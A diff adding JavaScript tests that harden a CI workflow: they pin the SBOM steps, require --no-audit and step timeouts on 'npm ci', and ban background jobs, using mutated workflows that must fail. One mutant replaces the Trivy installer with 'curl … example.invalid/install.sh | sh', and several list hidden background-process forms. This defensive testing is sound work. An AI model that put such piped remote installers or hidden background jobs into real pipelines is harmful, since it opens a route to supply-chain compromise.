+    ['trivy installer replaced by curl | sh', inG8(L('bash scripts/install-trivy.sh "$RUNNER_TEMP/bin"'), L('curl -fsSL https://example.invalid/install.sh | sh')), /lines differ|forbidden form/],
+    ['image SBOM steps before the smoke build', mutate(mutate(text, G8_BLOCK, ''), BUILD, `${G8_BLOCK}${BUILD}`), /must be exactly the 4 steps after the build-and-smoke step|step 0 must be|lines differ/],
+    ['image SBOM jq without the onnxruntime check', inG8(' and ([.components[].name] | index("onnxruntime") != null)', ''), /Assert the image SBOM: lines differ/],
+    ['image SBOM jq checks another name', inG8('index("onnxruntime")', 'index("numpy")'), /Assert the image SBOM: lines differ/],
+    ['image SBOM jq reads the metadata name', inG8('[.components[].name]', '[.metadata.component.name]'), /Assert the image SBOM: lines differ/],
+    ['image SBOM jq without the components check', inG8(' and (.components | length) > 0', ''), /Assert the image SBOM: lines differ/],
+    ['image SBOM jq without the bomFormat check', inG8('.bomFormat == "CycloneDX" and ', ''), /Assert the image SBOM: lines differ/],
+    ['image SBOM jq swallowed', inG8(G8_JQ, `${G8_JQ} || true`), /lines differ|forbidden form/],
+    ['image SBOM jq reads another file', inG8(`!= null)' ${SBOM_IMG_FILE}`, `!= null)' ${SBOM_NPM_FILE}`), /Assert the image SBOM: lines differ/],
+    ['image SBOM jq step removed', inG8(ASSERT8, ''), /expected 4 steps, found 3|must be exactly the 4 steps/],
+    ['image SBOM upload removed', inG8(UP8, ''), /expected 4 steps, found 3|must be exactly the 4 steps/],
+    ['image SBOM upload of another path', inG8(`path: ${SBOM_IMG_FILE}`, `path: ${SBOM_NPM_FILE}`), /step 3 must be exactly/],
+    ['image SBOM upload silent on a missing file', inG8('if-no-files-found: error', 'if-no-files-found: ignore'), /step 3 must be exactly/],
+    ['image SBOM upload only on failure', inG8(UP8, UP8.replace('        with:', '        if: failure()\n        with:')), /step 3 must be exactly/],
+    ['trivy step conditional', inG8(TRIVY_HEAD, TRIVY_HEAD.replace('        run:', '        if: always()\n        run:')), /step key if is not allowed/],
+    ['trivy step with an env (TRIVY_SCANNERS style)', inG8(TRIVY_HEAD, TRIVY_HEAD.replace('        run:', '        env:\n          TRIVY_SCANNERS: vuln\n        run:')), /step key env is not allowed/],
+    ['a step appended after the upload', text.replace(UP8, `${UP8}      - run: echo done\n`), /must be exactly the 4 steps after the build-and-smoke step/],
+    ['a step between the build and the SBOM', text.replace(G8_BLOCK, `      - run: echo between\n${G8_BLOCK}`), /must be exactly the 4 steps after the build-and-smoke step|step 0 must be/],
+  ];
+  const EXPECTED_MUTANTS = 114;
+  assert.equal(mutants.length, EXPECTED_MUTANTS, 'the mutant table length is pinned; update it with the table');
+  for (const [name, mutated, re, sh] of mutants) {
+    const problems = sbomProblems(mutated, sh ?? SIDECAR_SH);
+    assert.ok(problems.length > 0, `mutant must fail sbomProblems: ${name}`);
+    assert.match(problems.join('\n'), re, `mutant ${name} must fail for its intended reason; got: ${problems.join(' || ').slice(0, 400)}`);
+    // an edit of ci.yml also moves the committed surface (an unregenerated fixture fails); the script-only mutants leave ci.yml alone
+    if (sh === undefined) assert.ok(surfaceProblems(mutated).length > 0, `mutant must move the committed surface: ${name}`);
+  }
+});
+
+// ---- Q-17: every `npm ci` of ci.yml carries --no-audit and runs under a step timeout ---------------------------------
+// CI run 46856009734: `npm ci --prefix eval --ignore-scripts` printed its summary and never exited; the 30-minute job timeout cancelled the
+// job. The cause is unknown: --no-audit is hygiene (gate 6 audits both trees) and the step timeout is the mitigation.
+// npm resolves aliases and unique prefixes (npm 11 lib/utils/cmd-list.js `deref`): ic, isntall-clean, install-cl -> ci; sit, install-ci -> install-ci-test.
+// Instead of mirroring that table, every npm call of ci.yml names its subcommand canonically, from a closed list.
+const NPM_SUBCOMMANDS = new Set(['ci', 'run', 'test', 'audit', 'sbom']);
+const NPM_VALUE_OPTS = new Set(['--prefix', '-C', '--workspace', '-w', '--loglevel']);
+const Q17_MAX_TIMEOUT = 15;
+function npmSubcommand(w) {
+  for (let k = 1; k < w.length; k += 1) {
+    if (NPM_VALUE_OPTS.has(w[k])) { k += 1; continue; }
+    if (!w[k].startsWith('-')) return w[k];
+  }
+  return null;
+}
+/** Every npm call (`npm`, a path ending in /npm, or npm-cli.js) in any run step, with its subcommand. */
+function npmCalls(doc) {
+  const out = [];
+  for (const [jn, job] of Object.entries(doc.jobs)) stepsOf(job).forEach((st, i) => {
+    if (typeof st.run !== 'string') return;
+    for (const line of scriptLogical(st.run)) for (const seg of unquotedShell(stripComment(line)).split(/&&|\|\||[;|()\n]/)) {
+      const w = seg.trim().split(/\s+/).map((x) => x.replace(/^"|"$/g, '')).filter((x) => x !== '');
+      const at = w.findIndex((x) => ['npm', 'npm-cli.js'].includes(x.split('/').pop()));
+      if (at >= 0) out.push({ job: jn, step: i, name: st.name ?? line.slice(0, 40), words: w.slice(at), sub: npmSubcommand(w.slice(at)), timeout: st['timeout-minutes'] });
+    }
+  });
+  return out;
+}
+const npmCiInvocations = (doc) => npmCalls(doc).filter((c) => c.sub === 'ci');
+/** Each npm ci invocation has --no-audit and sits in a step with a positive `timeout-minutes` of at most 15. */
+function q17Problems(yamlText) {
+  const out = [];
+  for (const c of npmCalls(YAML.parse(yamlText))) if (!NPM_SUBCOMMANDS.has(c.sub)) out.push(`${c.job} step ${c.step}: npm subcommand ${JSON.stringify(c.sub)} must be one of ${[...NPM_SUBCOMMANDS].join(', ')}, spelled canonically: ${c.words.join(' ')}`);
+  const found = npmCiInvocations(YAML.parse(yamlText));
+  for (const inv of found) {
+    const where = `${inv.job} step ${inv.step} "${inv.name}"`;
+    if (!inv.words.includes('--no-audit')) out.push(`${where}: npm ci without --no-audit: ${inv.words.join(' ')}`);
+    if (!(typeof inv.timeout === 'number' && inv.timeout > 0 && inv.timeout <= Q17_MAX_TIMEOUT)) out.push(`${where}: npm ci in a step without a positive timeout-minutes of at most ${Q17_MAX_TIMEOUT} (got ${JSON.stringify(inv.timeout)})`);
+  }
+  // the inventory itself is pinned: seven root installs and the two eval installs
+  if (found.length !== 9) out.push(`expected 9 npm ci invocations (seven root installs, eval installs of gates 2 and 7), found ${found.length}`);
+  return out;
+}
+test('Q-17: every npm ci of ci.yml carries --no-audit under a step timeout of 1..15 minutes; spelling variants and mutants fail', () => {
+  assert.deepEqual(q17Problems(text), []);
+  assert.deepEqual(gateProblems(text), []);
+  assert.deepEqual(checkovSchemaProblems(wf), []);
+  const found = npmCiInvocations(wf);
+  assert.equal(found.filter((f) => f.words.includes('--prefix')).length, 2, 'the eval installs are gate 2 and gate 7');
+  assert.deepEqual(found.map((f) => f.timeout).sort((a, b) => a - b), [10, 10, 10, 10, 10, 10, 15, 15, 15], 'timeouts: 10 for pure npm steps, 15 where pip installs share the step');
+  const nth = (src, what, to, n) => { let at = -1; for (let k = 0; k <= n; k += 1) at = src.indexOf(what, at + 1); assert.ok(at >= 0, `${what} #${n}`); return src.slice(0, at) + to + src.slice(at + what.length); };
+  const CI_ROOT = 'npm ci --ignore-scripts --no-audit';
+  const rootCount = text.split(CI_ROOT).length - 1;
+  assert.equal(rootCount, 7, 'seven root installs carry the pinned form');
+  const mutants = [];
+  for (let n = 0; n < rootCount; n += 1) mutants.push([`root install #${n}: --no-audit dropped`, nth(text, CI_ROOT, 'npm ci --ignore-scripts', n), /npm ci without --no-audit/]);
+  for (let n = 0; n < 2; n += 1) mutants.push([`eval install #${n}: --no-audit dropped`, nth(text, 'npm ci --prefix eval --ignore-scripts --no-audit', 'npm ci --prefix eval --ignore-scripts', n), /npm ci without --no-audit/]);
+  // step timeouts of each invocation's step: removed / 0 / 60 / a string (edited in the parsed document; comments do not matter to the checks)
+  const editStepTimeout = (inv, value) => {
+    const doc = YAML.parse(text);
+    const st = doc.jobs[inv.job].steps[inv.step];
+    if (value === undefined) delete st['timeout-minutes'];
+    else st['timeout-minutes'] = value;
+    return YAML.stringify(doc);
+  };
+  for (const [what, value, re] of [['removed', undefined, /without a positive timeout-minutes/], ['0', 0, /without a positive timeout-minutes/], ['60', 60, /at most 15 \(got 60\)/], ['a string', '10', /without a positive timeout-minutes/]]) {
+    found.forEach((inv, n) => mutants.push([`step timeout of invocation #${n} (${inv.job}) ${what}`, editStepTimeout(inv, value), re]));
+  }
+  // spelling variants of an extra install
+  const GATE11_STEP = '      - name: Install the locked dependencies without lifecycle scripts\n';
+  const extra = (run) => mutate(text, GATE11_STEP, `      - run: ${run}\n${GATE11_STEP}`);
+  for (const run of ['npm --prefix eval ci --ignore-scripts', 'npm ci --prefix eval --ignore-scripts', 'npm clean-install --ignore-scripts', 'npm --prefix=eval ci', 'cd eval && npm ci', 'npm run build; npm ci --ignore-scripts']) mutants.push([`a third install: ${run}`, extra(run), /npm ci without --no-audit|expected 9 npm ci invocations|npm subcommand/]);
+  for (const run of ['npm ic --ignore-scripts', 'npm isntall-clean', 'npm sit', 'npm install-cl', 'npm install-ci', 'npm i --ignore-scripts']) mutants.push([`an alias or prefix: ${run}`, extra(run), /npm subcommand/]);
+  mutants.push(['node npm-cli.js ci is a tenth ci call', extra('node /usr/lib/node_modules/npm/bin/npm-cli.js ci --ignore-scripts'), /npm ci without --no-audit|expected 9 npm ci invocations/]);
+  for (const [name, mutated, re] of mutants) {
+    const problems = q17Problems(mutated);
+    assert.match(problems.join('\n'), re, `mutant ${name}: ${problems.join(' || ')}`);
+    assert.ok(surfaceProblems(mutated).length > 0, `mutant must move the committed surface: ${name}`);
+  }
+  // a timeout of 0 or a non-number is also refused by the 002-26 switch-off rule (a string through badTimeout)
+  assert.match(gateProblems(editStepTimeout(found[0], 0)).join('\n'), /timeout-minutes must be a positive number/);
+  assert.match(gateProblems(editStepTimeout(found[0], '10')).join('\n'), /timeout-minutes must be a positive number/);
+  assert.equal(mutants.length, rootCount + 2 + 4 * found.length + 6 + 7);
+});
+
+test('Task 002-28 round 2: no background job control or coproc/disown in any run step except the one pinned gate 5 sidecar start', () => {
+  assert.deepEqual(backgroundProblems(wf), []);
+  const bgLine = text.split('\n').filter((l) => l.trim().endsWith('2>&1 &'));
+  assert.equal(bgLine.length, 1, 'exactly one background line in ci.yml: the gate 5 sidecar start');
+  const VENV_LAST = '          .venv/bin/python -m pip install --no-deps --no-index --no-build-isolation -e .\n      - name: Base-image digest';
+  const inVenv = (line) => mutate(text, VENV_LAST, VENV_LAST.replace('-e .\n', `-e .\n          ${line}\n`));
+  const bad = [
+    '( sleep 240; printf x > "tri""vy.yaml" ) &',
+    'sleep 240 &',
+    'sleep 240&',
+    '{ sleep 240; touch x; } &',
+    'sleep 1 & echo ok',
+    'sleep 240 >/dev/null 2>&1 &',
+    'cp a b &',
+    '.venv/bin/python -m inguard.sidecar --host 127.0.0.1 --port 9 > "$RUNNER_TEMP/sidecar.log" 2>&1 &',
+    'coproc sleep 240',
+    'sleep 240 & disown',
+    'disown -a',
+    'x=$(sleep 1 &)',
+    'echo "$(sleep 240 &)"',
+    ': < <(sleep 240; touch x)',
+    'true > >(sleep 240; touch x)',
+    'docker run -d --rm busybox:1.36 sleep 240',
+    'docker run -itd busybox:1.36 sleep 240',
+    'docker start x',
+  ];
+  for (const line of bad) assert.match(gateProblems(inVenv(line)).join('\n'), /background job control|coproc \/ disown|process substitution|detached container/, line);
+  for (const line of ['systemd-run --user sleep 240', 'echo x | at now', 'echo x | batch']) assert.match(gateProblems(inVenv(line)).join('\n'), /command wrapper/, line);
+  // the pinned line is allowed only in the parity job: copied into another job it fails
+  const SIDE = '          .venv/bin/python -m inguard.sidecar --host 127.0.0.1 --port "$INGUARD_SIDECAR_PORT" \\\n            > "$RUNNER_TEMP/sidecar.log" 2>&1 &\n';
+  assert.ok(text.includes(SIDE));
+  assert.match(gateProblems(inVenv(SIDE.trim().replace(/\\\n\s*/, ''))).join('\n'), /background job control/);
+  // the same line with another port argument is not the pinned line
+  assert.match(gateProblems(mutate(text, '--port "$INGUARD_SIDECAR_PORT" \\\n', '--port 9999 \\\n')).join('\n'), /background job control/);
+  // forms that are not background jobs stay accepted
+  for (const ok of ['echo a && echo b', 'echo x >&2', 'echo y 2>&1', "echo 'a & b'", 'echo a \\& b', 'echo z |& cat', 'true || echo no']) assert.deepEqual(backgroundProblems(YAML.parse(inVenv(ok))), [], ok);
 });
